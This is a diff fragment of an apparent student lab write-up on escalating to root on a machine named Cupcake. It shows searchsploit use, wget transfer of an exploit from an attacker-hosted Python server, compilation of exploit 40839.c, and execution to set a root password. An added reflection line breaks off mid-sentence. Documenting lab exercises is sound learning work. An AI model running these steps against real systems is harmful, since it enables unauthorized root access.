@@ -9,3 +9,5 @@ To escalate privilege I used `searchsploit Linux Kernal` then pulled down the ex
 To transfer tfiles using python and wget I used `python3 -m http.server 8989` on Kali and then on Cupcake I used `wget HTTP://[kaliip]:8989/[file]`
 
 After transferring the exploit to cupcake I complied the exploit using `gcc 40839.c -o moo -lpthread -lcrypt`. I then executed ./moo and created a password for the root user.
+
+Reflection: In this lab I learned how to 
